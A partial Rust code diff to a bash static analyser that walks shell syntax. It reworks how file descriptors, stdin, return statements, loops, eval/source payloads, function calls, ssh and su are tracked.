+                    .with_fds(sc, r.fds, |w, sc| ((), w.node(body, sc, from)))
+                    .1;
                 for (fds, p) in r.out_procsubs {
                     let mut inner = sc.clone();
                     inner.fds.extend(fds);
-                    inner.fds.insert(0, Stdin::Unknown);
+                    inner.set_stdin(InputBinding::redirected(Stdin::Unknown));
                     self.node(&p, &mut inner, None);
                 }
                 // A group's redirect applies to every command in it; give it
@@ -876,23 +1265,90 @@ impl Walker<'_> {
                     inv.writes = r.writes;
                     self.out.invocations.push(inv);
                 }
-                last
+                flow
             }
             Node::Function(name, body) => {
                 sc.funcs
                     .insert(name.clone(), vec![Rc::new((**body).clone())]);
-                None
+                Flow::on(None)
             }
-            Node::Opaque {
-                construct: _,
-                words,
-            } => {
+            Node::Opaque { words } => {
                 for w in words {
-                    self.word_subs(w, sc);
+                    self.word_subs(w, sc, None);
                 }
-                None
+                Flow::on(None)
             }
         }
+    }
+
+    /// What follows the branches of an `if`, each walked in its `scope`:
+    /// the walk sees each one that goes on (`reached` and not returned), and
+    /// the `if` finishes with either's status. A branch that may not run was
+    /// judged all the same, but leaves nothing behind.
+    #[allow(clippy::too_many_arguments)]
+    fn branches(
+        &mut self,
+        sc: &mut Scope,
+        yes_reached: bool,
+        then: Flow,
+        yes: Scope,
+        no_reached: bool,
+        otherwise: Flow,
+        no: Scope,
+    ) -> Flow {
+        let mut by_status = Vec::new();
+        let mut scopes = Vec::new();
+        let mut fds = Vec::new();
+        for (reached, branch, scope) in [(yes_reached, then, yes), (no_reached, otherwise, no)] {
+            if !reached {
+                continue;
+            }
+            let falls = branch.falls;
+            by_status.push(Exits::of(branch, &scope));
+            if falls {
+                fds.push(scope.fds.clone());
+                scopes.push(scope);
+            }
+        }
+        sc.merge(scopes, join_descriptors(fds));
+        Exits::either_all(by_status.into_iter()).into_flow()
+    }
+
+    /// Walk `run` with these descriptors bound for its duration (one with no
+    /// tracked input is closed). The enclosing bindings are back afterwards,
+    /// where `run` goes on and at each exit it leaves by; changes to the rest
+    /// of the shell scope still take effect.
+    fn with_fds<T>(
+        &mut self,
+        sc: &mut Scope,
+        fds: Descriptors,
+        run: impl FnOnce(&mut Self, &mut Scope) -> (T, Flow),
+    ) -> (T, Flow) {
+        if fds.is_empty() {
+            return run(self, sc);
+        }
+        let saved: Vec<_> = fds
+            .into_iter()
+            .map(|(fd, input)| {
+                let held = sc.fds.remove(&fd);
+                if input.value.is_some() {
+                    sc.fds.insert(fd, input);
+                }
+                (fd, held)
+            })
+            .collect();
+        let (out, mut flow) = run(self, sc);
+        let restore = |s: &mut Scope| {
+            for (fd, held) in &saved {
+                match held {
+                    Some(input) => s.fds.insert(*fd, input.clone()),
+                    None => s.fds.remove(fd),
+                };
+            }
+        };
+        restore(sc);
+        flow.at_exits(restore);
+        (out, flow)
     }
 
     fn for_loop(
@@ -902,13 +1358,13 @@ impl Walker<'_> {
         body: &Node,
         sc: &mut Scope,
         from: Option<&str>,
-    ) {
+    ) -> Flow {
         let mut values: Option<Vec<String>> = Some(Vec::new());
         match words {
             None => values = None, // `for x; do`: the positional parameters
             Some(ws) => {
                 for w in ws {
-                    self.word_subs(w, sc);
+                    self.word_subs(w, sc, None);
                     let args = self.expand(w, sc);
                     for a in args {
                         match (a.text, a.glob, values.as_mut()) {
@@ -919,82 +1375,106 @@ impl Walker<'_> {
                 }
             }
         }
+        // The status is that of the last iteration's last command; a loop
+        // over nothing succeeds.
+        let mut flow = Flow::on(None);
         match values {
             Some(vals) if !vals.is_empty() && vals.len() <= MAX_FOR_VALUES => {
                 let mut outcomes = Vec::new();
                 let early = leaves_loop_early(body);
-                let mut stdin = sc.stdin();
-                // A `break` or `continue` can leave with fd 0 as it was
+                let mut fds = sc.fds.clone();
+                // A `break` or `continue` can leave with descriptors as they were
                 // before any iteration's redirect: keep each possible one.
-                let mut exits = vec![stdin.clone()];
+                let mut exits = Vec::new();
                 for v in &vals {
                     let mut inner = sc.clone();
-                    inner.set_stdin(stdin);
+                    if early {
+                        exits.push(fds.clone());
+                    }
+                    inner.fds = fds;
                     inner.set(var, Some(v.clone()));
-                    self.node(body, &mut inner, from);
-                    stdin = inner.stdin();
-                    exits.push(stdin.clone());
+                    let iteration = self.node(body, &mut inner, from);
+                    fds = std::mem::take(&mut inner.fds);
                     outcomes.push(inner);
+                    flow.returns.extend(iteration.returns);
+                    // A `return` in an iteration ends the invocation: no
+                    // later one runs.
+                    if !iteration.falls {
+                        flow.falls = false;
+                        break;
+                    }
                 }
                 if early {
-                    stdin = Stdin::join(exits);
+                    fds = join_descriptors(exits.into_iter().chain([fds]));
                 }
-                sc.merge(outcomes, stdin);
+                sc.merge(outcomes, fds);
                 sc.set(var, vals.last().cloned());
             }
-            Some(vals) if vals.is_empty() => {}
+            Some(vals) if vals.is_empty() => flow.status = Some(true),
             _ => {
                 sc.set(var, None);
                 let mut inner = sc.clone();
-                self.node(body, &mut inner, from);
-                let stdin = if values.is_some() && !leaves_loop_early(body) {
-                    inner.stdin()
+                let iteration = self.node(body, &mut inner, from);
+                let fds = if values.is_some() && !leaves_loop_early(body) {
+                    std::mem::take(&mut inner.fds)
                 } else {
-                    Stdin::join([sc.stdin(), inner.stdin()])
+                    join_descriptors([std::mem::take(&mut sc.fds), std::mem::take(&mut inner.fds)])
                 };
-                sc.merge(vec![inner], stdin);
+                sc.merge(vec![inner], fds);
                 sc.set(var, None);
+                flow.returns.extend(iteration.returns);
             }
         }
+        flow
     }
 
     /// Parse and walk a payload the shell would run. `same_shell`: `eval`,
-    /// `source` (cwd changes stick) vs. a child shell. Returns what
-    /// [`Walker::node`] does for a payload run in this shell, `None` for a
-    /// child shell's.
+    /// `source` (cwd changes stick) vs. a child shell. The payload inherits
+    /// the input bindings in `sc`. Returns what
+    /// [`Walker::node`] does for a payload run in this shell, and only that
+    /// it goes on for a child shell's.
     fn payload(
         &mut self,
         src: &str,
         sc: &mut Scope,
         same_shell: bool,
         class: &'static str,
-    ) -> Option<String> {
+    ) -> Flow {
         if self.depth >= MAX_DEPTH {
             self.out.note("nesting-depth");
-            return None;
+            return Flow::on(None);
         }
         match crate::normalize_heredoc_delimiters_all(src) {
             crate::NormalizedHeredocs::Single(norm) => match parse::parse_program_raw(&norm) {
                 Ok(n) => {
                     self.depth += 1;
-                    let last = if same_shell {
+                    let flow = if same_shell {
                         self.node(&n, sc, None)
                     } else {
+                        // A child shell is in no function of this one: a
+                        // `return` there reports an error and goes on.
+                        let outer = std::mem::take(&mut self.frames);
                         let mut inner = sc.clone();
                         self.node(&n, &mut inner, None);
-                        None
+                        self.frames = outer;
+                        Flow::on(None)
                     };
                     self.depth -= 1;
-                    last
+                    flow
                 }
                 Err(_) => {
                     self.out.note(class);
-                    None
+                    Flow::on(None)
                 }
             },
             crate::NormalizedHeredocs::Ambiguous(candidates) => {
                 self.out.note("heredoc-locale-delim");
                 self.depth += 1;
+                // A child shell is in no function of this one.
+                let outer = self.frames;
+                if !same_shell {
+                    self.frames = 0;
+                }
                 let mut any_parsed = false;
                 let mut outcomes = Vec::new();
                 for cand in &candidates {
@@ -1013,43 +1493,57 @@ impl Walker<'_> {
                     }
                 }
                 self.depth -= 1;
+                self.frames = outer;
                 if !any_parsed {
                     self.out.note(class);
                 } else if same_shell {
-                    let stdin = Stdin::join(outcomes.iter().map(Scope::stdin));
+                    let fds =
+                        join_descriptors(outcomes.iter_mut().map(|s| std::mem::take(&mut s.fds)));
                     let mut it = outcomes.into_iter();
                     if let Some(first) = it.next() {
                         *sc = first;
-                        sc.merge(it.collect(), stdin);
+                        sc.merge(it.collect(), fds);
                     }
                 }
-                None
+                Flow::on(None)
             }
         }
     }
 
     /// Walk the command substitutions inside a word.
-    fn word_subs(&mut self, w: &Word, sc: &mut Scope) {
+    fn word_subs(&mut self, w: &Word, sc: &mut Scope, preceding: Option<&Descriptors>) {
         match &w.parts {
-            Some(parts) => self.parts_subs(parts, sc),
+            Some(parts) => self.parts_subs(parts, sc, preceding),
             None => self.out.note("nested-parse-error"),
         }
     }
 
-    fn parts_subs(&mut self, parts: &[Part], sc: &mut Scope) {
+    fn parts_subs(&mut self, parts: &[Part], sc: &mut Scope, preceding: Option<&Descriptors>) {
         for p in parts {
-            if let Part::CmdSub(src) = p {
-                self.payload(src, sc, false, "nested-parse-error");
-            }
-            if let Part::VarOr {
-                default: Some(d), ..
-            } = p
-            {
-                if d.contains("$(") || d.contains('`') {
-                    if let Some(parts) = parse::parse_word(d) {
-                        self.parts_subs(&parts, sc);
+            match p {
+                Part::CmdSub(src) => {
+                    if let Some(fds) = preceding {
+                        self.with_fds(sc, fds.clone(), |w, sc| {
+                            ((), w.payload(src, sc, false, "nested-parse-error"))
+                        });
+                    } else {
+                        self.payload(src, sc, false, "nested-parse-error");
                     }
                 }
+                Part::Expansion { operands, .. } => {
+                    for word in operands {
+                        self.word_subs(word, sc, preceding);
+                    }
+                }
+                // Callers of walk can also supply a VarOr with a raw default.
+                Part::VarOr {
+                    default: Some(d), ..
+                } if d.contains("$(") || d.contains('`') => {
+                    if let Some(parts) = parse::parse_word(d) {
+                        self.parts_subs(&parts, sc, preceding);
+                    }
+                }
+                _ => {}
             }
         }
     }
@@ -1098,7 +1592,11 @@ impl Walker<'_> {
                         v
                     }
                 }
-                Part::VarOr { name, .. } => sc.vars.get(name).map(String::as_str),
+                Part::VarOr { name, .. }
+                | Part::Expansion {
+                    value_from: Some(name),
+                    ..
+                } => sc.vars.get(name).map(String::as_str),
                 _ => None,
             };
             match piece {
@@ -1121,17 +1619,17 @@ impl Walker<'_> {
         }
     }
 
-    /// Resolve redirects. `stdin` is what the command reads before them: a
-    /// pipe, or an enclosing group's document.
-    fn redirects(&mut self, rs: &[Redirect], sc: &mut Scope, stdin: Option<&Stdin>) -> Redirs {
+    /// Resolve redirects left to right. An operand is expanded with the
+    /// incoming bindings and the effects of any preceding redirects.
+    fn redirects(&mut self, rs: &[Redirect], sc: &mut Scope) -> Redirs {
         let mut r = Redirs::default();
         // Track bindings whose descriptor number Bash allocates at runtime.
-        let mut named_inputs: HashMap<&str, Stdin> = HashMap::new();
+        let mut named_inputs: HashMap<&str, InputBinding> = HashMap::new();
         for red in rs {
             let (var, red) = match red {
                 Redirect::NamedFd { var, inner } => {
                     if let Some(sub) = &var.subscript {
-                        sc.with_fds(r.bound(), |sc| self.word_subs(sub, sc));
+                        self.word_subs(sub, sc, Some(&r.bound()));
                     }
                     (Some(var), inner.as_ref())
                 }
@@ -1140,7 +1638,7 @@ impl Walker<'_> {
             let mut dup = None;
             let (to, mut input) = match red {
                 Redirect::File { fd, op, target } => {
-                    sc.with_fds(r.bound(), |sc| self.word_subs(target, sc));
+                    self.word_subs(target, sc, Some(&r.bound()));
                     let target = self.resolve(target, sc);
                     let to = fd.unwrap_or(match op {
                         RedirectOp::Read | RedirectOp::ReadWrite => 0,
@@ -1155,10 +1653,10 @@ impl Walker<'_> {
                     } else {
                         self.record_redirect_write(&mut r, &target, sc);
                         if matches!(op, RedirectOp::WriteBoth | RedirectOp::AppendBoth) {
-                            r.fds.insert(2, Stdin::Unknown);
+                            r.fds.insert(2, InputBinding::redirected(Stdin::Unknown));
                         }
                     }
-                    (to, Stdin::Unknown)
+                    (to, InputBinding::redirected(Stdin::Unknown))
                 }
                 Redirect::DupWord {
                     fd,
@@ -1166,7 +1664,7 @@ impl Walker<'_> {
                     target,
                     move_source,
                 } => {
-                    sc.with_fds(r.bound(), |sc| self.word_subs(target, sc));
+                    self.word_subs(target, sc, Some(&r.bound()));
                     let to = fd.unwrap_or(if *output { 1 } else { 0 });
                     let source = match (move_source, target.parts.as_deref()) {
                         (false, Some([Part::Var(name, _)])) => Some(name.as_str()),
@@ -1196,24 +1694,11 @@ impl Walker<'_> {
                             self.record_redirect_write(&mut r, &target, sc);
                             if matches!(fd, None | Some(1)) && var.is_none() {
                                 // `>&file` and `1>&file` both redirect stdout and stderr.
-                                r.fds.insert(2, Stdin::Unknown);
+                                r.fds.insert(2, InputBinding::redirected(Stdin::Unknown));
                             }
                         }
-                        (to, Stdin::Unknown)
+                        (to, InputBinding::redirected(Stdin::Unknown))
                     }
-                }
-                Redirect::FdDup {
-                    to: 0,
-                    from: Some(0),
-                    close_from: false,
-                } if var.is_none() => {
-                    // `0<&0` leaves fd 0 as it was: the command still reads it,
-                    // but nothing arranges to restore it afterwards, so it is
-                    // not recorded as a binding of its own.
-                    if !r.fds.contains_key(&0) {
-                        r.inherited = Some(r.held(0, sc, stdin));
-                    }
-                    continue;
                 }
                 Redirect::FdDup {
                     to,
@@ -1221,7 +1706,7 @@ impl Walker<'_> {
                     close_from,
                 } => {
                     dup = Some((*from, *close_from));
-                    (*to, Stdin::Unknown)
+                    (*to, InputBinding::redirected(Stdin::Unknown))
                 }
                 Redirect::HereDoc {
                     fd,
@@ -1234,7 +1719,7 @@ impl Walker<'_> {
                     let text = if *expand {
                         match body_parts {
                             Some(parts) => {
-                                sc.with_fds(r.bound(), |sc| self.parts_subs(parts, sc));
+                                self.parts_subs(parts, sc, Some(&r.bound()));
                                 Stdin::Text(body.clone())
                             }
                             None => {
@@ -1245,10 +1730,10 @@ impl Walker<'_> {
                     } else {
                         Stdin::Text(body.clone())
                     };
-                    (fd.unwrap_or(0), text)
+                    (fd.unwrap_or(0), InputBinding::redirected(text))
                 }
                 Redirect::HereString { fd, word } => {
-                    sc.with_fds(r.bound(), |sc| self.word_subs(word, sc));
+                    self.word_subs(word, sc, Some(&r.bound()));
                     if var.is_some_and(|v| {
                         writes_scalar(v) == Some(false) || sc.readonly.contains(&v.name)
                     }) {
@@ -1258,7 +1743,7 @@ impl Walker<'_> {
                         .resolve(word, sc)
                         .text
                         .map_or(Stdin::Unknown, Stdin::Text);
-                    (fd.unwrap_or(0), text)
+                    (fd.unwrap_or(0), InputBinding::redirected(text))
                 }
                 Redirect::ProcSub { fd, node, output } => {
                     if *output {
@@ -1268,7 +1753,7 @@ impl Walker<'_> {
                         inner.fds.extend(r.bound());
                         self.node(node, &mut inner, None);
                     }
-                    (*fd, Stdin::Unknown)
+                    (*fd, InputBinding::redirected(Stdin::Unknown))
                 }
                 Redirect::NamedFd { .. } => continue, // unwrapped above
             };
@@ -1278,13 +1763,16 @@ impl Walker<'_> {
                 if let Some(from) = from {
                     if var.is_none() && from == to {
                         // Copying or moving a descriptor onto itself changes
-                        // nothing. For fd 0, retain the inherited input.
+                        // nothing. For fd 0, the command still reads it, but
+                        // nothing arranges to restore it afterwards, so it is
+                        // not a binding of its own. Keep any binding an
+                        // earlier redirect in the list set.
                         if to == 0 && !r.fds.contains_key(&0) {
-                            r.inherited = Some(r.held(0, sc, stdin));
+                            r.inherited = Some(r.held(0, sc));
                         }
                         continue;
                     }
-                    input = r.held(from, sc, stdin);
+                    input = r.held(from, sc);
                     if close_from && (var.is_some() || from != to) {
                         moved_from = Some(from);
                     }
@@ -1295,7 +1783,7 @@ impl Walker<'_> {
                         if let Some(fd) =
                             sc.vars.get(&var.name).and_then(|value| value.parse().ok())
                         {
-                            r.fds.insert(fd, Stdin::Unknown);
+                            r.fds.insert(fd, InputBinding::redirected(Stdin::Unknown));
                         }
                     }
                     continue;
@@ -1319,7 +1807,7 @@ impl Walker<'_> {
             }
             if let Some(from) = moved_from {
                 if let Some(input) = r.fds.get_mut(&from) {
-                    *input = Stdin::Unknown;
+                    *input = InputBinding::redirected(Stdin::Unknown);
                 } else {
                     // No earlier destination saved this binding for restoration.
                     r.moved_from_scope.insert(from);
@@ -1345,15 +1833,9 @@ impl Walker<'_> {
 
     /// Walk one simple command. Returns what it feeds a following pipeline
     /// stage (its literal output if it is an `echo`/`printf`/`cat <<EOF`,
-    /// else unknown) with its command name, and the target of a `cd` that
-    /// cannot be entered when the command's status is its failure.
-    fn simple(
-        &mut self,
-        s: &Simple,
-        sc: &mut Scope,
-        piped: Option<Stdin>,
-        from: Option<String>,
-    ) -> (Feed, Option<String>) {
+    /// else unknown) with its command name, and where control goes
+    /// afterwards ([`Flow`]).
+    fn simple(&mut self, s: &Simple, sc: &mut Scope, written_from: Option<&str>) -> (Feed, Flow) {
         // After a failed-cd chain the cwd may be either of two directories:
         // judge the command from the other one too, on a scope that is
         // dropped afterwards.
@@ -1367,33 +1849,37 @@ impl Walker<'_> {
             other.cwd = Some(target);
             other.spelled = None;
             let start = self.out.invocations.len();
-            self.simple_at(s, &mut other, piped.clone(), from.clone());
+            self.simple_at(s, &mut other, written_from);
             for inv in &mut self.out.invocations[start..] {
                 inv.speculative = true;
             }
         }
-        self.simple_at(s, sc, piped, from)
+        self.simple_at(s, sc, written_from)
     }
 
     fn simple_at(
         &mut self,
         s: &Simple,
         sc: &mut Scope,
-        piped: Option<Stdin>,
-        from: Option<String>,
-    ) -> (Feed, Option<String>) {
+        written_from: Option<&str>,
+    ) -> (Feed, Flow) {
         // Substitutions run first, in the current cwd.
         for a in &s.assigns {
             if let Some(v) = &a.value {
-                self.word_subs(v, sc);
+                self.word_subs(v, sc, None);
             }
         }
         for w in &s.words {
-            self.word_subs(w, sc);
+            self.word_subs(w, sc, None);
         }
+        let mut output_args = Vec::new();
         for p in &s.procsubs {
             let mut inner = sc.clone();
-            self.node(p, &mut inner, None);
+            if p.output {
+                output_args.push((&p.node, inner));
+            } else {
+                self.node(&p.node, &mut inner, None);
+            }
         }
         let assigns: Vec<(String, Arg)> = s
             .assigns
@@ -1426,7 +1912,7 @@ impl Walker<'_> {
         } else {
             &mut *sc
         };
-        let mut r = self.redirects(&s.redirects, redirect_scope, piped.as_ref());
+        let mut r = self.redirects(&s.redirects, redirect_scope);
         if argv.is_empty() {
             r.apply_moves(sc, true);
             // Bare assignments set shell variables.
@@ -1440,82 +1926,121 @@ impl Walker<'_> {
                 inv.writes = r.writes;
                 self.out.invocations.push(inv);
             }
-            return (None, None);
+            return (None, Flow::on(None));
         }
 
-        let piped_input = piped.is_some();
         // Inherit the enclosing input or persistent stdin when fd 0 was left alone.
         let stdin = r
             .binding(0)
             .or(r.inherited.take())
-            .or(piped)
-            .or_else(|| sc.fds.get(&0).cloned());
+            .unwrap_or_else(|| sc.stdin());
 
         let mut inv = Invocation::new(argv, sc.cwd.clone());
         inv.assigns = assigns;
         inv.writes = std::mem::take(&mut r.writes);
-        inv.stdin = stdin;
-        inv.piped_from = from;
+        inv.stdin = stdin.value.clone();
         let mut extra = Vec::new();
         self.peel(&mut inv, &mut extra);
+        let consumes_stdin = inv.via.contains(&"xargs");
+        // The stage whose output the command still reads once its redirects
+        // are applied: a peeled xargs has already taken stdin for its
+        // arguments.
+        let reads = if consumes_stdin {
+            &[][..]
+        } else {
+            &stdin.producers
+        };
+        let written = written_from.filter(|_| sc.pipe_context == PipeContext::LocalStage);
+        inv.set_pipe_producers(reads, written);
         if inv.argv.first().is_some_and(|a| a.text.is_none()) {
             // `$CMD args`: anything could run, including a `cd`.
             self.out.note("computed-command");
         }
-        // `exec 3<<EOF` with no command to run: its redirections stay open
-        // in this shell, so a later `bash <&3` reads the document. (Behind
-        // `builtin`, bash restores the descriptors afterwards.)
-        let keeps_redirs = inv.name() == Some("exec") && inv.via.iter().all(|v| *v == "command");
+        let keeps_redirects = inv.name() == Some("exec") && inv.via.iter().all(|v| *v == "command");
         let name = inv.name().map(str::to_owned);
+        for (node, mut inner) in output_args {
+            // This pipe receives writes to the argument. A tee writes its
+            // effective input to that path, including redirected input.
+            let value = if name.as_deref() == Some("tee") {
+                inv.stdin.clone().unwrap_or(Stdin::Unknown)
+            } else {
+                Stdin::Unknown
+            };
+            inner.set_stdin(InputBinding::redirected(value));
+            self.node(node, &mut inner, None);
+        }
         let func = inv
             .argv
             .first()
             .and_then(Arg::as_str)
             .filter(|_| inv.via.is_empty())
             .and_then(|n| sc.funcs.get(n).cloned());
+        // Only recognize status when the syntax names one of these builtins
+        // without expansions, redirects or a launcher in front.
+        let literal = if inv.via.is_empty()
+            && s.assigns.is_empty()
+            && s.redirects.is_empty()
+            && s.procsubs.is_empty()
+            && func.is_none()
+        {
+            match inv.argv.first().and_then(Arg::as_str) {
+                Some(":" | "true") => Some(true),
+                Some("false") => Some(false),
+                _ => None,
+            }
+        } else {
+            None
+        };
         if !r.moved_from_scope.is_empty() {
-            r.apply_moves(sc, func.is_some() || inv.is_shell_builtin() || keeps_redirs);
+            let same_shell = func.is_some() || inv.is_shell_builtin() || keeps_redirects;
+            r.apply_moves(sc, same_shell);
         }
-        if keeps_redirs {
-            sc.fds.extend(r.fds.iter().map(|(n, t)| (*n, t.clone())));
-        }
-        let run = |sc: &mut Scope| {
+        let run = |w: &mut Self, sc: &mut Scope| -> (Option<Stdin>, Flow) {
             if r.fails && matches!(name.as_deref(), Some("cd" | "pushd" | "popd")) {
                 // A redirect that cannot be opened stops the command, if the
                 // filesystem is as it looks now: the cwd is uncertain.
-                self.out.note("cd-target");
+                w.out.note("cd-target");
                 sc.cwd = None;
-                (None, None)
+                (None, Flow::on(None))
             } else if let Some(bodies) = func {
-                (None, self.call(&bodies, sc, inv.piped_from.as_deref()))
+                (None, w.call(&bodies, sc, written_from))
             } else {
-                let feed = self.semantics(&inv, sc);
+                // SSH forwards the effective input, including redirects on
+                // an enclosing local group or function call.
+                let (feed, mut flow) = w.semantics(&inv, sc, reads, r.fails);
                 // A `cd` that cannot enter its target reports it through the
                 // walker, as does `eval` or `source` for a payload ending in one.
-                (feed, self.failed_cd.take())
+                let failed_cd = w.failed_cd.take();
+                flow.failed_cd = flow.failed_cd.or(failed_cd);
+                if flow.falls && flow.status.is_none() {
+                    // Such a `cd` fails; a bare `true` or `false` is its status.
+                    flow.status = if flow.failed_cd.is_some() {
+                        Some(false)
+                    } else {
+                        literal
+                    };
+                }
+                (feed, flow)
             }
         };
-        // A command with stdin of its own, a pipe or a redirect on it, runs
-        // what it walks (a child shell's program, `eval`, a function body, a
-        // script it wrote) on that input, whether or not the caller tracks
-        // fd 0: the caller's own is back when the command returns. Any other
-        // command shadows tracked stdin only when it replaces it. A peeled
-        // xargs has already taken stdin for its arguments.
-        let shadows_stdin = r.fds.contains_key(&0)
-            || piped_input
-            || (sc.fds.contains_key(&0) && inv.via.contains(&"xargs"));
-        // fd 0 is handled separately because the peeled command may have
-        // consumed or replaced the input; all other redirects are visible
-        // to nested evaluation too.
-        r.fds.remove(&0);
-        let (feed, failed_cd) =
-            sc.with_fds(if keeps_redirs { HashMap::new() } else { r.fds }, |sc| {
-                if shadows_stdin {
-                    sc.with_stdin(inv.stdin.clone(), run)
-                } else {
-                    run(sc)
-                }
-            });
+        if consumes_stdin && (r.fds.contains_key(&0) || sc.fds.contains_key(&0)) {
+            r.fds.insert(
+                0,
+                InputBinding {
+                    value: inv.stdin.clone(),
+                    ..InputBinding::default()
+                },
+            );
+        }
+        let (feed, flow) = if keeps_redirects {
+            // A bare exec keeps its redirects in this shell.
+            sc.fds.extend(r.fds);
+            run(self, sc)
+        } else {
+            // A function or payload inherits every effective descriptor
+            // for the duration of the command.
+            self.with_fds(sc, r.fds, run)
+        };
         // Known content written to a file (`cat > x.sh <<EOF`).
         if let Some(Stdin::Text(t)) = &feed {
             for p in inv.writes.iter().flatten() {
@@ -1537,48 +2062,93 @@ impl Walker<'_> {
         for (fds, p) in r.out_procsubs {
             let mut inner = sc.clone();
             inner.fds.extend(fds);
-            inner.fds.insert(0, piped_out.clone());
+            inner.set_stdin(InputBinding::redirected(piped_out.clone()));
             self.node(&p, &mut inner, None);
         }
-        (name.map(|n| (feed.unwrap_or(Stdin::Unknown), n)), failed_cd)
+        (name.map(|n| (feed.unwrap_or(Stdin::Unknown), n)), flow)
     }
 
     /// Run a shell function's body in the caller's shell, where it reads
     /// what a pipeline hands the call: `from` names the stage before it.
-    /// Returns what [`Walker::node`] does for the body.
-    fn call(&mut self, bodies: &[Rc<Node>], sc: &mut Scope, from: Option<&str>) -> Option<String> {
+    /// The call goes on in what the body left, by the status it left with:
+    /// a `return` is one way for it to end.
+    fn call(&mut self, bodies: &[Rc<Node>], sc: &mut Scope, from: Option<&str>) -> Flow {
         if self.depth >= MAX_DEPTH {
             self.out.note("function-recursion");
-            return None;
+            return Flow::on(None);
         }
         self.depth += 1;
-        let last = if let [body] = bodies {
-            self.node(body, sc, from)
+        self.frames += 1;
+        let mut outcomes = None;
+        let exits = if let [body] = bodies {
+            Exits::invocation(self.node(body, sc, from), sc)
         } else {
-            let mut outcomes = Vec::new();
+            let mut scopes = Vec::new();
+            let mut exits = Vec::new();
             for b in bodies {
                 let mut inner = sc.clone();
-                self.node(b, &mut inner, from);
-                outcomes.push(inner);
+                let flow = self.node(b, &mut inner, from);
+                exits.push(Exits::invocation(flow, &inner));
+                scopes.push(inner);
             }
-            let stdin =
-                Stdin::join(std::iter::once(sc.stdin()).chain(outcomes.iter().map(Scope::stdin)));
-            sc.merge(outcomes, stdin);
-            None
+            outcomes = Some(scopes);
+            Exits::either_all(exits.into_iter())
         };
+        self.frames -= 1;
         self.depth -= 1;
-        last
+        if let Some(scopes) = outcomes {
+            // One of the bodies runs; each outcome already carries the
+            // incoming descriptors it leaves alone, so the state from before
+            // the call is no exit of its own.
+            let fds = join_descriptors(scopes.iter().map(|s| s.fds.clone()));
+            sc.merge(scopes, fds);
+        }
+        let mut flow = exits.finish(sc, Vec::new());
+        flow.falls = true;
+        flow
     }
 
     /// Apply what the shell itself does with this command: `cd`, variable
     /// builtins, `eval`, shells fed code, interpreters fed code. Returns
-    /// the literal text the command prints, for a following pipe stage.
-    fn semantics(&mut self, inv: &Invocation, sc: &mut Scope) -> Option<Stdin> {
-        let name = inv.name()?.to_owned();
+    /// the literal text the command prints, for a following pipe stage, and
+    /// where control goes afterwards ([`Flow`]). `fails`: a redirection on
+    /// the command cannot be opened, which stops it before it runs.
+    /// `stdin_producers` names the stages the command can read from.
+    fn semantics(
+        &mut self,
+        inv: &Invocation,
+        sc: &mut Scope,
+        stdin_producers: &[String],
+        fails: bool,
+    ) -> (Option<Stdin>, Flow) {
+        let flow = Flow::on(None);
+        let Some(name) = inv.name().map(str::to_owned) else {
+            return (None, flow);
+        };
         let args = inv.args();
         let in_shell = inv.in_shell();
         match name.as_str() {
             "cd" | "pushd" | "popd" if in_shell => self.cd(&name, args, &inv.assigns, sc),
+            // `return [n]` ends the function or sourced file it is in, with
+            // the status `n` (modulo 256) or, without `n`, the last one.
+            // Elsewhere bash reports an error and goes on; so it does when a
+            // redirection on the `return` cannot be opened.
+            "return" if in_shell && !fails && self.frames > 0 => {
+                let status = args
+                    .first()
+                    .and_then(Arg::as_str)
+                    .and_then(|n| n.trim().parse::<i64>().ok())
+                    .map(|n| n & 0xff == 0);
+                return (
+                    None,
+                    Flow {
+                        falls: false,
+                        status,
+                        returns: vec![(status, sc.clone())],
+                        ..Flow::default()
+                    },
+                );
+            }
             "export" | "declare" | "typeset" | "local" | "readonly" if in_shell => {
                 let nameref = args.iter().any(|a| {
                     a.as_str()
@@ -1621,28 +2191,40 @@ impl Walker<'_> {
                 }
             }
             "read" | "mapfile" | "readarray" | "getopts" | "printf" if in_shell => {
-                return self.assigning_builtin(&name, inv, sc);
+                return (self.assigning_builtin(&name, inv, sc), flow);
             }
             "source" | "." if in_shell => {
                 let script = args.first().and_then(|a| inv.path(a));
                 match script.and_then(|p| sc.files.get(&p).cloned()) {
-                    // The payload runs in this shell: its last command decides the status.
-                    Some(src) => self.failed_cd = self.payload(&src, sc, true, "shell-payload"),
+                    // The payload runs in this shell: its last command decides
+                    // the status, and a `return` in it ends no more than the
+                    // file, leaving the caller what it had then.
+                    Some(src) => {
+                        self.frames += 1;
+                        let payload = self.payload(&src, sc, true, "shell-payload");
+                        self.frames -= 1;
+                        let mut flow = Exits::invocation(payload, sc).finish(sc, Vec::new());
+                        flow.falls = true;
+                        return (None, flow);
+                    }
                     None => {
                         // An unread file can set any variable.
                         self.out.note("source");
                         let home = sc.vars.get("HOME").cloned();
                         sc.vars.clear();
+                        sc.inherited_shell = None;
                         if let Some(h) = home {
                             sc.vars.insert("HOME".to_owned(), h);
                         }
                     }
                 }
             }
+            // The payload runs in this shell, inside the function it may be
+            // in: a `return` there returns from that function.
             "eval" => {
                 if args.iter().all(|a| a.text.is_some()) {
                     let src: Vec<&str> = args.iter().filter_map(Arg::as_str).collect();
-                    self.failed_cd = self.payload(&src.join(" "), sc, true, "eval-payload");
+                    return (None, self.payload(&src.join(" "), sc, true, "eval-payload"));
                 } else {
                     self.out.note("eval-computed");
                 }
@@ -1653,10 +2235,13 @@ impl Walker<'_> {
                     .filter(|a| !(a.is("-n") || a.is("-e") || a.is("-E")))
                     .map(Arg::as_str)
                     .collect();
-                return Some(words.map_or(Stdin::Unknown, |w| Stdin::Text(w.join(" ") + "\n")));
+                return (
+                    Some(words.map_or(Stdin::Unknown, |w| Stdin::Text(w.join(" ") + "\n"))),
+                    flow,
+                );
             }
             "cat" if args.is_empty() || args.iter().all(|a| a.is("-")) => {
-                return inv.stdin.clone();
+                return (inv.stdin.clone(), flow);
             }
             "mkdir" => {
                 for a in args.iter().filter(|a| !a.is_option()) {
@@ -1693,22 +2278,8 @@ impl Walker<'_> {
                     self.created.insert(p);
                 }
             }
-            "ssh" => self.ssh(inv, sc),
-            "su" => {
-                let mut it = args.iter();
-                while let Some(a) = it.next() {
-                    if a.is("-c") || a.is("--command") {
-                        match it.next().and_then(Arg::as_str) {
-                            Some(src) => {
-                                self.payload(src, sc, false, "shell-payload");
-                            }
-                            None => self.out.note("shell-payload-computed"),
-                        }
-                        return None;
-                    }
-                }
-                self.stdin_payload(inv, sc);
-            }
+            "ssh" => self.ssh(inv, stdin_producers),
+            "su" => self.su(inv, sc, stdin_producers),
             n if SHELLS.contains(&n) => self.shell(inv, sc),
             n if is_interpreter(n) => {
